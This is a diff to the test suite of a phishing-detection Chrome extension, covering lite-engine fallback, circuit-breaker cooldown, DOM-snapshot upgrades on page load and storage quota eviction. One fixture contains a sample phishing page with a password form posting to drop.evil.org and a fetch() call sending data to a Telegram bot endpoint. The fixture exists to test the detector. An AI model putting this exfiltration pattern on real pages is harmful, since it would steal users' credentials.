@@ -12,15 +12,24 @@ const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const EXT_DIR = path.resolve(__dirname, "../chrome_extension");
 const utils = require("../chrome_extension/ext_utils.js");
 
-function createBackgroundHarness({ nativeHandler, failNative = false, initialLocal = {} }) {
+function createBackgroundHarness({
+  nativeHandler,
+  failNative = false,
+  initialLocal = {},
+  initialSession = {},
+  tabSnapshotHtml = null,
+  failLocalQuotaOnce = false
+}) {
   const localStore = { ...initialLocal };
-  const sessionStore = {};
+  const sessionStore = { ...initialSession };
   const dynamicRules = new Map();
+  let quotaFailPending = Boolean(failLocalQuotaOnce);
   const listeners = {
     onInstalled: [],
     onStartup: [],
     onStorageChanged: [],
     onBeforeNavigate: [],
+    onCompleted: [],
     onContextMenuClicked: [],
     onTabRemoved: [],
     onMessage: [],
@@ -35,7 +44,7 @@ function createBackgroundHarness({ nativeHandler, failNative = false, initialLoc
 
   const EXT_ID = "abcdefghijklmnopabcdefghijklmnop";
 
-  function makeStorageArea(storeObj) {
+  function makeStorageArea(storeObj, isLocal = false) {
     return {
       async get(keys) {
         if (typeof keys === "string") {
@@ -51,6 +60,12 @@ function createBackgroundHarness({ nativeHandler, failNative = false, initialLoc
         return { ...storeObj };
       },
       async set(obj) {
+        if (isLocal && quotaFailPending && "liteScanHistory" in obj) {
+          quotaFailPending = false;
+          const qErr = new Error("QUOTA_BYTES quota exceeded");
+          qErr.name = "QuotaExceededError";
+          throw qErr;
+        }
         Object.assign(storeObj, obj);
       },
       async remove(keys) {
@@ -76,7 +91,8 @@ function createBackgroundHarness({ nativeHandler, failNative = false, initialLoc
           onDisconnect: { addListener: (fn) => discListeners.push(fn) },
           postMessage: (msg) => {
             nativeCalls.push(msg);
-            if (failNative) {
+            const shouldFail = typeof failNative === "function" ? failNative(msg) : failNative;
+            if (shouldFail) {
               chromeMock.runtime.lastError = { message: "Specified native messaging host not found." };
               queueMicrotask(() => {
                 for (const fn of discListeners) fn();
@@ -93,8 +109,8 @@ function createBackgroundHarness({ nativeHandler, failNative = false, initialLoc
       }
     },
     storage: {
-      local: makeStorageArea(localStore),
-      session: makeStorageArea(sessionStore),
+      local: makeStorageArea(localStore, true),
+      session: makeStorageArea(sessionStore, false),
       onChanged: { addListener: (fn) => listeners.onStorageChanged.push(fn) }
     },
     action: {
@@ -126,7 +142,13 @@ function createBackgroundHarness({ nativeHandler, failNative = false, initialLoc
       }
     },
     webNavigation: {
-      onBeforeNavigate: { addListener: (fn) => listeners.onBeforeNavigate.push(fn) }
+      onBeforeNavigate: { addListener: (fn) => listeners.onBeforeNavigate.push(fn) },
+      onCompleted: { addListener: (fn) => listeners.onCompleted.push(fn) }
+    },
+    permissions: {
+      async contains() {
+        return true;
+      }
     },
     tabs: {
       async update(tabId, props) {
@@ -137,6 +159,9 @@ function createBackgroundHarness({ nativeHandler, failNative = false, initialLoc
       },
       async sendMessage(tabId, payload) {
         tabMessages.push({ tabId, payload });
+        if (payload?.type === "URL_CHECKER_GET_DOM_SNAPSHOT" && tabSnapshotHtml) {
+          return { html: tabSnapshotHtml };
+        }
         return {};
       },
       onRemoved: { addListener: (fn) => listeners.onTabRemoved.push(fn) }
@@ -282,7 +307,7 @@ test("background.js: preemptive DNR sync installs blocklist rules >= 500000 and 
   assert.ok(rules.every((r) => r.id >= 500000 && r.action.type === "block"));
 });
 
-test("background.js: sets red '!' error badge when Native Host disconnects during Auto-Guard", async () => {
+test("background.js: falls back to Lite Engine with Circuit Breaker cooldown when Native Host is unavailable, and sets '!' only on business error", async () => {
   const h = createBackgroundHarness({
     initialLocal: { autoGuardEnabled: true },
     failNative: true
@@ -291,12 +316,44 @@ test("background.js: sets red '!' error badge when Native Host disconnects durin
   await h.listeners.onBeforeNavigate[0]({
     frameId: 0,
     tabId: 7,
-    url: "https://suspicious-target.xyz/login"
+    url: "https://paypa1-verify.xyz/login"
   });
 
-  assert.equal(h.badgeState.text, "!");
-  assert.equal(h.badgeState.color, "#dc2626");
-  assert.match(h.badgeState.title, /Ошибка защиты/);
+  // Fallback to Lite Engine blocks typosquatting without setting red '!' error badge
+  assert.notEqual(h.badgeState.text, "!");
+  assert.equal(h.sessionStore.tabReports["7"].engine_mode, "lite");
+  assert.ok(h.sessionStore.nativeHostState.unavailableUntil > Date.now());
+  assert.equal(h.tabUpdates.length, 1);
+  assert.match(h.tabUpdates[0].url, /warning\.html\?id=/);
+  assert.equal(h.nativeCalls.length, 1);
+
+  // Second navigation during cooldown skips Native Host completely
+  await h.listeners.onBeforeNavigate[0]({
+    frameId: 0,
+    tabId: 8,
+    url: "https://google.com/"
+  });
+  assert.equal(h.nativeCalls.length, 1);
+  assert.equal(h.sessionStore.tabReports["8"].verdict, "SAFE");
+
+  // Business error (msg.ok === false) from a working Native Host sets '!' without enabling cooldown
+  const hBiz = createBackgroundHarness({
+    initialLocal: { autoGuardEnabled: true },
+    nativeHandler: (msg) => ({
+      id: msg.id,
+      ok: false,
+      error: "Invalid scan payload"
+    })
+  });
+  await hBiz.listeners.onBeforeNavigate[0]({
+    frameId: 0,
+    tabId: 9,
+    url: "https://suspicious-target.xyz/login"
+  });
+  assert.equal(hBiz.badgeState.text, "!");
+  assert.equal(hBiz.badgeState.color, "#dc2626");
+  assert.match(hBiz.badgeState.title, /Ошибка защиты/);
+  assert.equal(hBiz.sessionStore.nativeHostState, undefined);
 });
 
 test("background.js: sends skip_network_fetch=true for one-time links, blocks CRITICAL, and handles Allow Once", async () => {
@@ -722,4 +779,159 @@ test("ui/formatters.js: domain age, bytes, relative time, and fallback checks", 
   assert.equal(checks.find((c) => c.id === "domain_age")?.status, "fail");
   assert.equal(checks.find((c) => c.id === "dom_phishing")?.status, "fail");
   assert.equal(checks.find((c) => c.id === "js_exploit")?.status, "pass");
+});
+
+// ---------------------------------------------------------------------------
+// 3. Lite Engine Fallback, Circuit Breaker, onCompleted, DNR & Quota tests
+// ---------------------------------------------------------------------------
+
+test("background.js: URL_CHECKER_NATIVE_CALL routes health/scan/get_scan/history/metrics/demos/force_reconnect in Lite mode", async () => {
+  let nativeDown = true;
+  const h = createBackgroundHarness({
+    failNative: () => nativeDown,
+    nativeHandler: (msg) => {
+      if (msg.action === "health") {
+        return {
+          id: msg.id,
+          ok: true,
+          data: { status: "ok", capabilities: { aiodns: true, playwright: true, feeds: {} } }
+        };
+      }
+      return { id: msg.id, ok: true, data: {} };
+    }
+  });
+  const dashSender = { id: h.EXT_ID, url: `chrome-extension://${h.EXT_ID}/dashboard.html` };
+  const call = (action, payload = {}) =>
+    new Promise((resolve) => {
+      h.listeners.onMessage[0]({ type: "URL_CHECKER_NATIVE_CALL", action, payload }, dashSender, resolve);
+    });
+
+  // 1. health falls back to lite and activates cooldown
+  const hRes = await call("health");
+  assert.equal(hRes.ok, true);
+  assert.equal(hRes.data.status, "lite");
+  assert.equal(hRes.data.engine_mode, "lite");
+  assert.ok(hRes.data.brands_count >= 300);
+
+  // 2. scan runs in Lite mode
+  const sRes = await call("scan", { url: "https://paypa1-verify.xyz/login" });
+  assert.equal(sRes.ok, true);
+  assert.equal(sRes.data.engine_mode, "lite");
+  assert.match(sRes.data.scan_id, /^lite_/);
+  assert.equal(sRes.data.recommended_action, "hard_block");
+
+  // 3. get_scan retrieves lite_* from liteScanHistory
+  const gRes = await call("get_scan", { scan_id: sRes.data.scan_id });
+  assert.equal(gRes.ok, true);
+  assert.equal(gRes.data.scan_id, sRes.data.scan_id);
+
+  // 4. history returns liteScanHistory
+  const histRes = await call("history", { limit: 10 });
+  assert.equal(histRes.ok, true);
+  assert.equal(histRes.data.length, 1);
+  assert.equal(histRes.data[0].scan_id, sRes.data.scan_id);
+
+  // 5. metrics returns local Lite metrics
+  const mRes = await call("metrics");
+  assert.equal(mRes.ok, true);
+  assert.equal(mRes.data.engine_mode, "lite");
+  assert.equal(mRes.data.total_scans, 1);
+
+  // 6. demos returns built-in Lite demo items
+  const dRes = await call("demos");
+  assert.equal(dRes.ok, true);
+  assert.ok(Array.isArray(dRes.data) && dRes.data.length >= 3);
+
+  // 7. clear_history empties liteScanHistory
+  const clrRes = await call("clear_history");
+  assert.equal(clrRes.ok, true);
+  const histAfter = await call("history", { limit: 10 });
+  assert.equal(histAfter.data.length, 0);
+
+  // 8. force_reconnect recovers to Deep Engine when Native Host comes back
+  nativeDown = false;
+  const recRes = await call("health", { force_reconnect: true });
+  assert.equal(recRes.ok, true);
+  assert.equal(recRes.data.engine_mode, "deep");
+  assert.equal(h.localStore.hasEverConnectedNative, true);
+});
+
+test("background.js: Auto-Guard onCompleted upgrades UNVERIFIED Lite tab via DOM snapshot and respects allowedOnceUrls without looping", async () => {
+  const maliciousDom = `
+    <html><body>
+      <form action="https://drop.evil.org/steal"><input type="password" name="p"></form>
+      <script>fetch("https://api.telegram.org/bot123456789:AAFakeTokenValue1234567890abcd/sendMessage")</script>
+    </body></html>
+  `;
+  const h = createBackgroundHarness({
+    initialLocal: { autoGuardEnabled: true },
+    failNative: true,
+    tabSnapshotHtml: maliciousDom
+  });
+
+  const targetUrl = "https://unknown-phish-site.org/login";
+  await h.listeners.onBeforeNavigate[0]({ frameId: 0, tabId: 21, url: targetUrl });
+  // URL-only Lite scan is UNVERIFIED -> not blocked yet
+  assert.equal(h.sessionStore.tabReports["21"].verdict, "UNVERIFIED");
+  assert.equal(h.tabUpdates.length, 0);
+
+  // onCompleted fetches DOM snapshot and upgrades to CRITICAL -> redirects to warning.html
+  await h.listeners.onCompleted[0]({ frameId: 0, tabId: 21, url: targetUrl });
+  assert.equal(h.sessionStore.tabReports["21"].verdict, "CRITICAL");
+  assert.equal(h.tabUpdates.length, 1);
+  assert.match(h.tabUpdates[0].url, /warning\.html\?id=/);
+
+  // Now simulate user clicking "Allow Once" and re-navigating -> must NOT loop on onCompleted
+  h.localStore.allowedOnceUrls = [targetUrl];
+  await h.listeners.onBeforeNavigate[0]({ frameId: 0, tabId: 22, url: targetUrl });
+  assert.equal(h.sessionStore.tabAllowedOnceUrls["22"], targetUrl);
+  await h.listeners.onCompleted[0]({ frameId: 0, tabId: 22, url: targetUrl });
+  assert.equal(h.tabUpdates.length, 1); // no second redirect!
+});
+
+test("background.js: DNR sync failure does not set red '!' badge unless hasEverConnectedNative is true", async () => {
+  const hFresh = createBackgroundHarness({
+    initialLocal: { autoGuardEnabled: true },
+    failNative: true
+  });
+  await hFresh.listeners.onInstalled[0]();
+  assert.notEqual(hFresh.badgeState.text, "!");
+
+  const hReturning = createBackgroundHarness({
+    initialLocal: { autoGuardEnabled: true, hasEverConnectedNative: true },
+    failNative: true
+  });
+  await hReturning.listeners.onInstalled[0]();
+  assert.equal(hReturning.badgeState.text, "!");
+  assert.equal(hReturning.badgeState.color, "#dc2626");
+});
+
+test("background.js: evicts oldest half of liteScanHistory on storage.local QuotaExceededError", async () => {
+  const seedHistory = Array.from({ length: 10 }, (_, i) => ({
+    scan_id: `lite_seed_${i}`,
+    engine_mode: "lite",
+    target_url: `https://example-${i}.org/`,
+    timestamp: new Date().toISOString(),
+    risk_score: 0,
+    verdict: "UNVERIFIED",
+    findings: []
+  }));
+  const h = createBackgroundHarness({
+    initialLocal: { liteScanHistory: seedHistory },
+    failNative: true,
+    failLocalQuotaOnce: true
+  });
+  const dashSender = { id: h.EXT_ID, url: `chrome-extension://${h.EXT_ID}/dashboard.html` };
+  const res = await new Promise((resolve) => {
+    h.listeners.onMessage[0](
+      { type: "URL_CHECKER_NATIVE_CALL", action: "scan", payload: { url: "https://google.com/" } },
+      dashSender,
+      resolve
+    );
+  });
+  assert.equal(res.ok, true);
+  assert.equal(res.data.engine_mode, "lite");
+  // 11 entries -> QuotaExceededError -> evicted to floor(11/2) = 5 newest entries
+  assert.equal(h.localStore.liteScanHistory.length, 5);
+  assert.equal(h.localStore.liteScanHistory[0].scan_id, res.data.scan_id);
 });
